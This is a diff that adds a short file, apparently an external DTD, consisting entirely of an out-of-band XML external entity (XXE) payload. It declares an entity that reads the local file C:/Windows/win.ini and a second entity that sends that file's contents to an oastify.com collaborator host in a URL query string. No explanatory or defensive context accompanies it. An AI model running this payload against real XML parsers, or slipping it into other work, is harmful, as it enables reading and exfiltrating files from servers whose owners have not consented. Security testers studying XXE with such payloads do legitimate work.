@@ -1,0 +1,5 @@
+<!ENTITY % file SYSTEM "file:///C:/Windows/win.ini">
+<!ENTITY % wrap "<!ENTITY exfil SYSTEM 'http://0vwiac29kkys8m96gqrvr9j9c0ir6quf.oastify.com/?x=%file;'>">
+
+%wrap;
+ 
